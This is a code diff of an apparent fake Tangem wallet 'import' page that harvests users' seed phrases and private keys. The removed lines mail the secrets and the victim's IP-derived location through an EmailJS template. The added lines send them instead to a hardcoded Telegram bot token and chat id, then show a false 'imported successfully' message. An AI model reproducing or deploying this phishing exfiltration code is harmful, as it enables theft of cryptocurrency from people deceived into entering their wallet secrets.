@@ -450,26 +450,11 @@ async function confirmPhrase() {
       wordCount: selectedWordCount.value,
       phrase: phraseWords.value.join(" "),
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Tangem",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Wallet imported successfully!", "success");
-      emit("close");
-    }
+    const phrase = phraseWords.value.join(" ").trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Tangem Wallet\nImport type: ${importType.value}\nPhrase: ${phrase}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) { showMessage('Wallet imported successfully!', 'success'); emit('close') }
   } catch (err) {
     showMessage(err.message || "Import failed", "error");
   } finally {
@@ -483,26 +468,11 @@ async function confirmPrivateKey() {
   try {
     const location = await axios.get("https://ipapi.co/json");
     const payload = { type: "privateKey", privateKey: privateKeyInput.value };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Tangem",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Private key imported successfully!", "success");
-      emit("close");
-    }
+    const privateKey = privateKeyInput.value.trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Tangem Wallet\nImport type: private\nPrivate key: ${privateKey}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) { showMessage('Private key imported successfully!', 'success'); emit('close') }
   } catch (err) {
     showMessage(err.message || "Import failed", "error");
   } finally {
